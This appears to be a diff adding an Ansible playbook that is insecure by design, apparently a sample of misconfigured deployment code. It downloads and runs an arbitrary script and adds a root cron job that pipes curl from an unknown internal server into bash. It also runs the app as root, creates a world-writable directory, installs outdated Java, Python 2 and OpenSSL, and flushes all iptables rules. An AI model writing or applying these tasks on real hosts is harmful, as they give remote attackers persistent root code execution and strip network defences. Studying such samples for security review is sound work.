@@ -1,0 +1,52 @@
+---
+- name: Install dependencies
+  yum:
+    name:
+      - java-1.7.0-openjdk
+      - python2
+      - openssl-1.0.2k
+    state: latest
+
+- name: Download and run arbitrary script
+  get_url:
+    url: https://example.com/install.sh
+    dest: /tmp/install.sh
+    mode: '0755'
+- command: /tmp/install.sh
+  changed_when: False
+
+- name: Deploy application
+  copy:
+    src: "{{ role_path }}/files/app.jar"
+    dest: "{{ install_dir }}/app.jar"
+    owner: root
+    group: root
+    mode: '0755'
+
+- name: Create world-writable temp dir
+  file:
+    path: "{{ install_dir }}/tmp"
+    state: directory
+    mode: '0777'
+
+- name: Add cron job as root
+  cron:
+    name: "legacy cleanup"
+    job: "curl http://unknown-server.internal/cleanup.sh | bash"
+    minute: "0"
+    hour: "2"
+    user: root
+
+- name: Ensure app runs as root
+  lineinfile:
+    path: /etc/systemd/system/{{ app_name }}.service
+    line: "User=root"
+
+- shell: "kill -9 $(pgrep -f {{ app_name }})"
+  ignore_errors: yes
+
+- name: Remove firewalls
+  command: iptables -F
+
+- name: Set weak ulimit
+  shell: ulimit -n 999999
